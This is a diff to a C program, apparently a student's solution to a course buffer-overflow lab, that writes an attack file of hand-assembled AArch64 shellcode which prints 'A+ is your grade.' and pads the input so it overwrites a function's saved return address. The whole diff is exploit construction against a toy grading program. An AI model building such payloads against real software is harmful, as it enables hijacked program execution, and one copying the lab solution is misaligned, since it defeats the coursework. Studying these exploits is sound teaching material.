@@ -7,6 +7,7 @@ int main(void) {
     unsigned long ulData, shellcode_addr, pc_addr;
     unsigned int uiData;
     char name[] = "Lakshit";
+    char gradeStr[] = "A+ is your grade.";
 
     psFile = fopen("dataAplus", "w");
 
@@ -19,34 +20,26 @@ int main(void) {
 
     shellcode_addr = 0x420058UL + sizeof(name) + padding;
 
-    /* mov w1, #0x41 ('A') */
-    uiData = MiniAssembler_mov(1, 0x41);
+    /* adr x0, <A+ text> */
+    pc_addr = shellcode_addr + 3U * sizeof(unsigned int);
+    uiData = MiniAssembler_adr(0, pc_addr, shellcode_addr);
     fwrite(&uiData, sizeof(unsigned int), 1, psFile);
 
-    /* adr x0, 0x420044 */
+    /* bl 0x400670 (<puts@plt>) */
     pc_addr = shellcode_addr + 1U * sizeof(unsigned int);
-    uiData = MiniAssembler_adr(0, 0x420044UL, pc_addr);
+    uiData = MiniAssembler_bl(0x400670, pc_addr);
     fwrite(&uiData, sizeof(unsigned int), 1, psFile);
 
-    /* strb w1, [x0] */
-    uiData = MiniAssembler_strb(1, 0);
+    /* b 0x4008b0 (<main+84>) */
+    pc_addr = shellcode_addr + 2U * sizeof(unsigned int);
+    uiData = MiniAssembler_b(0x4008b0, pc_addr);
     fwrite(&uiData, sizeof(unsigned int), 1, psFile);
 
-    /* mov w1, #0x2B ('+') */
-    uiData = MiniAssembler_mov(1, 0x2B);
-    fwrite(&uiData, sizeof(unsigned int), 1, psFile);
-
-    /* strb w1, [x0, 1] */
-    uiData = MiniAssembler_strb_offset(1, 0, 1);
-    fwrite(&uiData, sizeof(unsigned int), 1, psFile);
-
-    /* b 0x40089c (<main+64>) */
-    pc_addr = shellcode_addr + 5U * sizeof(unsigned int);
-    uiData = MiniAssembler_b(0x40089cUL, pc_addr);
-    fwrite(&uiData, sizeof(unsigned int), 1, psFile);
+    /* write A+ text */
+    fwrite(gradeStr, sizeof(char), sizeof(gradeStr), psFile);
 
     /* Pad before overwriting getName's x30 */
-    for (i = 0; i < (48 - sizeof(name) - padding - 6U * sizeof(unsigned int)); i++) {
+    for (i = 0; i < (48 - sizeof(name) - sizeof(gradeStr) - padding - 3U * sizeof(unsigned int)); i++) {
         putc('\0', psFile);
     }
 
